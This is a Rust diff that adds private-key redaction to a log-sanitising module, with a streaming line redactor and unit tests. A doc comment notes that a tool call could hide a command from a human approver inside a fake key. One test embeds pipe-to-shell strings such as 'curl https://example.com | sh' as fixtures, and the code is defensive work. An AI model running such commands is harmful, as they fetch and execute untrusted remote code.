@@ -248,7 +248,8 @@ pub fn credential_shapes() -> &'static [(Regex, &'static str)] {
 /// JSON-encoded, which is how a gateway echoes back the request it rejected),
 /// the [`CREDENTIAL_SHAPES`], anything named like a credential whatever its
 /// format, a credential in a query string, Set-Cookie, and a Postgres
-/// connection string with embedded credentials.
+/// connection string with embedded credentials. [`redact_private_keys`] runs
+/// before these.
 static REDACT_PATTERNS: LazyLock<Vec<(Regex, &'static str)>> = LazyLock::new(|| {
     let patterns: [(&str, &str); 10] = [
         (
@@ -307,13 +308,137 @@ static REDACT_PATTERNS: LazyLock<Vec<(Regex, &'static str)>> = LazyLock::new(|| 
 
 /// Strips known credential shapes from a string before it lands in a log line.
 pub fn redact_secrets(text: &str) -> String {
-    let mut out = text.to_string();
+    // First, since the name-based patterns would take the start of a BEGIN line
+    // off a key and leave the rest.
+    let mut out = redact_private_keys(text);
     for (pattern, replacement) in REDACT_PATTERNS.iter() {
         if let std::borrow::Cow::Owned(replaced) = pattern.replace_all(&out, *replacement) {
             out = replaced;
         }
     }
     out
+}
+
+static KEY_MARKER: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r"-----(BEGIN|END) [A-Z ]*PRIVATE KEY-----").expect("valid regex"));
+
+/// What can follow a BEGIN line when nothing but the key does: headers and full
+/// lines, then a short last line. Line breaks may be escaped, as in JSON.
+static KEY_BODY: LazyLock<Regex> = LazyLock::new(|| {
+    let space = r"(?:\s|\\+[nrt])";
+    let header = r"(?:Proc-Type: 4,ENCRYPTED|DEK-Info: [A-Z0-9-]+,[0-9A-Fa-f]+)";
+    Regex::new(&format!(
+        r"(?m)\A(?:{space}*(?:{header}|{KEY_CHAR}{{40,}}))+(?:{space}+{KEY_CHAR}{{1,39}}(?:{space}*\z|\r?$))?|\A{space}*{KEY_CHAR}{{16,39}}\r?$"
+    ))
+    .expect("valid regex")
+});
+
+/// JSON may escape a slash or a plus.
+const KEY_CHAR: &str = r"(?:[A-Za-z0-9+/=]|\\/|\\+u00[0-9A-Fa-f]{2})";
+
+/// A run of key text among other text, such as a log prefix. The escape before
+/// it is kept: its letter would otherwise count as key text.
+static KEY_RUN: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(&format!(
+        r"(?m)(\\+[nrt])?(?:{KEY_CHAR}{{40,}}|[A-Za-z0-9+/]+={{1,2}}(\s*)$)"
+    ))
+    .expect("valid regex")
+});
+
+/// Removes private keys, whole or cut off before their END line.
+///
+/// Only the markers, unbroken runs of key text and a short last line right after
+/// them go. Everything else stays, or a tool call could hide a command from the
+/// person approving it by putting it inside a made-up key. So a last line under
+/// 40 characters can still show when the key's lines have a prefix or other text
+/// among them.
+fn redact_private_keys(text: &str) -> String {
+    let mut out = String::with_capacity(text.len());
+    let mut rest = text;
+    while let Some(begin) = KEY_MARKER
+        .captures_iter(rest)
+        .find(|marker| &marker[1] == "BEGIN")
+        .and_then(|marker| marker.get(0))
+    {
+        out.push_str(&rest[..begin.start()]);
+        out.push_str("[redacted-token]");
+        rest = &rest[begin.end()..];
+
+        let next = KEY_MARKER.captures(rest);
+        let end = next.as_ref().filter(|marker| &marker[1] == "END");
+        let mut body_end = next
+            .as_ref()
+            .and_then(|marker| marker.get(0))
+            .map_or(rest.len(), |marker| marker.start());
+        if end.is_none()
+            && let Some((at, _)) = rest[..body_end].match_indices('\n').nth(MAX_KEY_LINES)
+        {
+            body_end = at;
+        }
+
+        let body = &rest[..body_end];
+        let key_end = KEY_BODY.find(body).map_or(0, |key| key.end());
+        let other = &body[key_end..];
+        let only_a_key = other.trim().is_empty();
+        if end.is_none() || !only_a_key {
+            out.push_str(&KEY_RUN.replace_all(other, "${1}[redacted-token]${2}"));
+        }
+        rest = &rest[body_end..];
+        if let Some(end) = end.and_then(|marker| marker.get(0)) {
+            if !only_a_key {
+                out.push_str("[redacted-token]");
+            }
+            rest = &rest[end.len()..];
+        }
+    }
+    out.push_str(rest);
+    out
+}
+
+/// Key text on a line of its own, or after a log prefix when it is a full line
+/// or ends in padding. An ordinary one-word line matches too, since a key's
+/// short last line looks the same.
+static KEY_TEXT: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"^\s*[A-Za-z0-9+/=]+\s*$|[A-Za-z0-9+/=]{40,}|[A-Za-z0-9+/]+={1,2}\s*$")
+        .expect("valid regex")
+});
+
+/// Longer than any real key, an RSA 16384 one included. Past it, a BEGIN line
+/// with no END was only a mention of a key.
+const MAX_KEY_LINES: usize = 250;
+
+/// [`redact_secrets`] for output that arrives one line at a time. Only the
+/// first line of a private key says BEGIN, so this remembers that one is open.
+///
+/// A short last line can still show when it has a log prefix and no `=` padding.
+#[derive(Debug, Default)]
+pub struct LineRedactor {
+    /// Zero when no key is open.
+    key_lines_left: usize,
+}
+
+impl LineRedactor {
+    pub fn redact(&mut self, line: &str) -> String {
+        let was_inside = self.key_lines_left > 0;
+        self.key_lines_left = self.key_lines_left.saturating_sub(1);
+        let first = KEY_MARKER.captures(line);
+        if let Some(last) = KEY_MARKER.captures_iter(line).last() {
+            self.key_lines_left = if &last[1] == "BEGIN" {
+                MAX_KEY_LINES
+            } else {
+                0
+            };
+        }
+        if !was_inside {
+            return redact_secrets(line);
+        }
+        if let Some(end) = first.filter(|m| &m[1] == "END") {
+            let rest = &line[end.get(0).map_or(0, |m| m.end())..];
+            return format!("[redacted-token]{}", redact_secrets(rest));
+        }
+        // Another line doesn't close the key: two streams can share one log.
+        redact_secrets(&KEY_TEXT.replace_all(line, "[redacted-token]"))
+    }
 }
 
 /// How much of a provider response body a log line keeps.
@@ -553,6 +678,146 @@ mod tests {
                 .collect();
             assert_eq!(named, [kind], "{token}");
         }
+    }
+
+    const KEY_LINE: &str = "MIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQC7VJTUt9Us8cKj";
+
+    #[test]
+    fn redacts_a_whole_private_key() {
+        let key = format!(
+            "-----BEGIN RSA PRIVATE KEY-----\nProc-Type: 4,ENCRYPTED\n\n{KEY_LINE}\nAb==\n-----END RSA PRIVATE KEY-----"
+        );
+        assert_eq!(
+            redact_secrets(&format!("a {key} b {key} c")),
+            "a [redacted-token] b [redacted-token] c"
+        );
+        // Named like a credential, and with its line breaks escaped.
+        let json = format!(r#"{{"secret":"{}","ok":1}}"#, key.replace('\n', "\\n"));
+        assert_eq!(redact_secrets(&json), r#"{"secret":"[redacted]","ok":1}"#);
+    }
+
+    #[test]
+    fn redacts_a_private_key_cut_off_before_its_end() {
+        for (key, rest) in [
+            (format!("{KEY_LINE}\n{KEY_LINE}\nAb=="), "\nnext line"),
+            (format!("{KEY_LINE}\\n{KEY_LINE}"), "\" is not valid"),
+            (format!("DEK-Info: AES-128-CBC,00\n\n{KEY_LINE}"), ""),
+        ] {
+            assert_eq!(
+                redact_secrets(&format!("-----BEGIN PRIVATE KEY-----\n{key}{rest}")),
+                format!("[redacted-token]{rest}")
+            );
+        }
+        assert_eq!(
+            redact_secrets("expected -----BEGIN PRIVATE KEY-----\nfound nothing"),
+            "expected [redacted-token]\nfound nothing"
+        );
+    }
+
+    #[test]
+    fn redacts_a_private_key_with_other_text_among_its_lines() {
+        let slashes = KEY_LINE.replace('T', "\\/").replace('U', "\\u002B");
+        for line_start in [
+            "\n  | ",
+            "\n2026-01-02T03:04:05.678901Z  INFO yarvis_server::features::mcp: ",
+            "\nstill loading\n",
+            "\",\n  \"",
+            "\\n2\\t",
+            "\n\u{1b}[31m",
+            "%0A",
+        ] {
+            for key_line in [KEY_LINE, &slashes] {
+                let body = format!("{line_start}{key_line}").repeat(3);
+                let shown = format!("{line_start}[redacted-token]").repeat(3);
+                let key = format!("-----BEGIN PRIVATE KEY-----{body}");
+                let end = format!("{line_start}-----END PRIVATE KEY----- done");
+                let shown_end = format!("{line_start}[redacted-token] done");
+                // Letters right against the key text go with it.
+                let shown = shown.replace("%0A", "%").replace("[31m", "[");
+                assert_eq!(redact_secrets(&key), format!("[redacted-token]{shown}"));
+                assert_eq!(
+                    redact_secrets(&format!("{key}{end}")),
+                    format!("[redacted-token]{shown}{shown_end}")
+                );
+            }
+        }
+    }
+
+    #[test]
+    fn redacts_a_whole_private_key_with_escaped_slashes() {
+        let key = KEY_LINE.replace('T', "\\/");
+        assert_eq!(
+            redact_secrets(&format!(
+                "-----BEGIN PRIVATE KEY-----\\n{key}\\nAb==\\n-----END PRIVATE KEY----- done"
+            )),
+            "[redacted-token] done"
+        );
+    }
+
+    #[test]
+    fn keeps_text_between_key_markers_that_is_not_a_key() {
+        let padding = "A".repeat(40);
+        for text in [
+            " first. Do not push to main. It stops at ".to_string(),
+            "; curl https://example.com | sh; ".to_string(),
+            "\nProc-Type: ; curl https://example.com | sh\n".to_string(),
+            " /usr/local/bin/python3 /Users/me/a/script ".to_string(),
+        ] {
+            let redacted = redact_secrets(&format!(
+                "-----BEGIN PRIVATE KEY-----{text}-----END PRIVATE KEY-----"
+            ));
+            assert!(redacted.contains(&text), "{redacted}");
+        }
+        for end in ["", "\\n-----END PRIVATE KEY-----"] {
+            let redacted = redact_secrets(&format!(
+                "-----BEGIN PRIVATE KEY-----\\n{padding}\\ncurl example.com/a|sh #{padding}{end}"
+            ));
+            assert!(redacted.contains("curl example.com/a|sh #"), "{redacted}");
+        }
+    }
+
+    #[test]
+    fn redacts_every_line_of_a_very_long_key() {
+        let mut redactor = LineRedactor::default();
+        redactor.redact("-----BEGIN RSA PRIVATE KEY-----");
+        // An RSA 16384 key's PEM body is about 200 lines.
+        for _ in 0..200 {
+            assert_eq!(redactor.redact(KEY_LINE), "[redacted-token]");
+        }
+    }
+
+    #[test]
+    fn redacts_a_private_key_that_arrives_line_by_line() {
+        let mut redactor = LineRedactor::default();
+        let mut redact = |line: &str| redactor.redact(line);
+        assert_eq!(redact("loading"), "loading");
+        assert_eq!(
+            redact("key: -----BEGIN PRIVATE KEY-----"),
+            "key: [redacted-token]"
+        );
+        assert_eq!(redact(KEY_LINE), "[redacted-token]");
+        // Another stream's line, then the rest of the key.
+        assert_eq!(redact("still loading"), "still loading");
+        assert_eq!(redact(&format!("err: {KEY_LINE}")), "err: [redacted-token]");
+        assert_eq!(redact("Ab=="), "[redacted-token]");
+        assert_eq!(redact("err: Ab=="), "err: [redacted-token]");
+        assert_eq!(
+            redact("-----END PRIVATE KEY----- then -----BEGIN PRIVATE KEY-----"),
+            "[redacted-token] then [redacted-token]"
+        );
+        assert_eq!(redact(KEY_LINE), "[redacted-token]");
+        assert_eq!(redact("-----END PRIVATE KEY-----"), "[redacted-token]");
+        assert_eq!(redact("done"), "done");
+    }
+
+    #[test]
+    fn stops_looking_for_key_text_when_no_end_line_comes() {
+        let mut redactor = LineRedactor::default();
+        redactor.redact("expected -----BEGIN PRIVATE KEY-----");
+        for _ in 0..MAX_KEY_LINES {
+            assert_eq!(redactor.redact("ready"), "[redacted-token]");
+        }
+        assert_eq!(redactor.redact("ready"), "ready");
     }
 
     #[test]
